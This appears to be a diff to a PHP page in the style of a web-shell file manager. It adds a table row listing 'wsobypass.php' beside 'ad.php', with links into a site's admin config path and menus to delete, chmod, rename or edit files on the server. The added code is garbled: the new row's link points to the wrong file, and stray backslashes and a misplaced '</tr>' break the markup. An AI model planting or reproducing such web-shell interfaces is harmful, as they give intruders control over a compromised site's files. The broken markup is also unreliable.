@@ -50,14 +50,23 @@ MielPops!
 \
 \
 \
-<table width=800 border=0 cellpadding=3 cellspacing=1 align=center><tbody><tr class=first><td><center>[+] Names [+]</center><td><center>[+] Bites [+]</center><td><center>[+] Permission Copy [+]</center><td><center>[+] Modified [+]</center><tr class=first><td><td><td><td><tr><td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?filesrc=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config;/admin/ad.php&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config;/admin">ad.php</a><td><center>24.294 KB</center><td><center><font color=green>-rw-r--r--</font></center><td><center><form method=get action="?option&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config;/admin">\
+<table width=800 border=0 cellpadding=3 cellspacing=1 align=center><tbody><tr class=first><td><center>[+] Names [+]</center><td><center>[+] Bites [+]</center><td><center>[+] Permission Copy [+]</center><td><center>[+] Modified [+]</center><tr class=first><td><td><td><td>
+<tr><td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?filesrc=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config;/admin/ad.php&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config;/admin">ad.php</a><td><center>24.294 KB</center><td><center><font color=green>-rw-r--r--</font></center><td><center><form method=get action="?option&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config;/admin">\
 <select name=opt>\
 <option value selected> Menu </option>\
 <option value=delete>[+] Delete [+]</option>\
 <option value=chmod>[+] Chmod [+]</option>\
 <option value=rename>[+] Rename [+]</option>\
 <option value=edit>[+] Edit [+]</option>\
-</select>\
+</select>\</tr>
+<tr><td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?filesrc=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config;/admin/ad.php&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config;/admin">wsobypass.php</a><td><center>1.05 MB</center><td><center><font color=green>-rw-r--r--</font></center><td><center><form method=get action="?option&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config;/admin">\
+<select name=opt>\
+<option value selected> Menu </option>\
+<option value=delete>[+] Delete [+]</option>\
+<option value=chmod>[+] Chmod [+]</option>\
+<option value=rename>[+] Rename [+]</option>\
+<option value=edit>[+] Edit [+]</option>\
+</select>\</tr>
 \
 \
 \
